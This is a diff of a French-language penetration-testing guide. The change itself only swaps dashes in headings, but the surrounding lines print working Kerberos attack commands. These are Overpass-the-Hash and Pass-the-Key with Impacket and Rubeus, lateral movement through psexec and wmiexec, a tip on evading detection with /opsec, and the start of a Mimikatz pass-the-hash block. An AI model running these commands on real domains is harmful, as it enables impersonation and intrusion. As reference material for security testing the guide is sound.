@@ -469,7 +469,7 @@ Cette distinction a une conséquence opérationnelle concrète : dans un environ
 
 **Exploitation :**
 
-**Impacket (Linux) — Overpass-the-Hash avec hash NT :**
+**Impacket (Linux) - Overpass-the-Hash avec hash NT :**
 
 ```bash
 impacket-getTGT -dc-ip 10.10.10.10 domain.local/user -hashes :2a3de7fe356ee524cc9f3d579f2e0aa7
@@ -477,7 +477,7 @@ export KRB5CCNAME=user.ccache
 impacket-psexec domain.local/user@target.domain.local -k -no-pass
 ```
 
-**Impacket (Linux) — Pass-the-Key avec clé AES256 :**
+**Impacket (Linux) - Pass-the-Key avec clé AES256 :**
 
 ```bash
 impacket-getTGT -dc-ip 10.10.10.10 domain.local/user -aesKey <AES256_HEX>
@@ -487,22 +487,22 @@ impacket-wmiexec -k -no-pass domain.local/user@target.domain.local
 
 `getTGT.py` supporte aussi `-service <SPN>` pour demander directement un ticket de service via AS-REQ, sans passer par un TGS-REQ supplémentaire.
 
-**Rubeus (Windows) — Overpass-the-Hash avec hash NT :**
+**Rubeus (Windows) - Overpass-the-Hash avec hash NT :**
 
 ```bash
 Rubeus.exe asktgt /domain:domain.local /user:user /rc4:<hash NT> /ptt
 ```
 
-**Rubeus (Windows) — Pass-the-Key avec clé AES256 (recommandé en production) :**
+**Rubeus (Windows) - Pass-the-Key avec clé AES256 (recommandé en production) :**
 
 ```bash
 Rubeus.exe asktgt /domain:domain.local /user:user /aes256:<AES256_HEX> /ptt /opsec
 ```
 
 > [!NOTE]
-> Rubeus effectue un véritable AS-REQ/AS-REP et **ne nécessite pas de droits admin** pour obtenir un TGT au nom de sa propre session. Le flag `/opsec` ajuste le trafic généré pour se rapprocher d'une authentification Windows native — pertinent uniquement avec AES ; en RC4, l'usage de l'etype `0x17` est lui-même un signal fort, `/opsec` ne change rien à ce fait.
+> Rubeus effectue un véritable AS-REQ/AS-REP et **ne nécessite pas de droits admin** pour obtenir un TGT au nom de sa propre session. Le flag `/opsec` ajuste le trafic généré pour se rapprocher d'une authentification Windows native - pertinent uniquement avec AES ; en RC4, l'usage de l'etype `0x17` est lui-même un signal fort, `/opsec` ne change rien à ce fait.
 
-**Mimikatz (Windows) — sekurlsa::pth :**
+**Mimikatz (Windows) - sekurlsa::pth :**
 
 ```bash
 # Overpass-the-Hash via hash NT
